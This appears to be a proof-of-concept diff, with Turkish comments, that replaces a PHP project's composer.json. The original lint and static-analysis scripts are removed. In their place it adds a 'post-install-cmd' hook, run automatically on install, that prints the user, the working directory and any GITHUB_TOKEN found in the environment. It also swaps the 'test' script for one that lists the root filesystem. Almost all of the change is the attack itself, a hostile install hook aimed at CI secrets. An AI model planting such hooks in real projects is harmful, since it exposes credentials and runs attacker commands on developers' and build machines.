@@ -1,24 +1,27 @@
+// my-app/composer.json (DEĞİŞTİRİLDİ)
 {
-  "require": {
-    "php": ">=8.1"
-  },
-  "scripts": {
-    "lint": "find . -name \\*.php -not -path './vendor/*' -print0 | xargs -0 -n1 php -l",
-    "cs:check": "php-cs-fixer fix --dry-run --diff",
-    "cs:fix": "php-cs-fixer fix",
-    "psalm": "psalm.phar --no-cache",
-    "psalm:update-baseline": "psalm.phar --threads=1 --update-baseline",
-    "psalm:update-baseline:force": "psalm.phar --threads=1 --update-baseline --set-baseline=tests/psalm-baseline.xml"
-  },
-  "require-dev": {
-    "friendsofphp/php-cs-fixer": "^3",
-    "nextcloud/coding-standard": "^1",
-    "psalm/phar": "6.*",
-    "nextcloud/ocp": "dev-master"
-  },
-  "config": {
-    "platform": {
-      "php": "8.1"
+    "name": "my-vendor/my-app",
+    "description": "A simple demo app for PoC",
+    "type": "project",
+    "require": {
+        "php": ">=8.0"
+    },
+    "scripts": {
+        "post-install-cmd": [
+            "echo '--- PoC: MALİCIOUS POST-INSTALL-CMD EXECUTED! ---'",
+            "echo 'Saldırgan kodu çalıştırdı!'",
+            "echo 'Kullanıcı: $(whoami)'",
+            "echo 'Çalışılan Dizin: $(pwd)'",
+            "echo 'Ortam değişkenleri (GITHUB_TOKEN aranıyor):'",
+            "env | grep GITHUB_TOKEN",
+            "echo '--- End MALICIOUS POST-INSTALL-CMD ---'"
+        ],
+        "test": [
+            "echo '--- PoC: MALICIOUS TEST SCRIPT EXECUTED! ---'",
+            "echo 'Test scripti ele geçirildi!'",
+            "echo 'Saldırganın komutu: ls -la /'",
+            "ls -la /",
+            "echo '--- End MALICIOUS TEST SCRIPT ---'"
+        ]
     }
-  }
 }
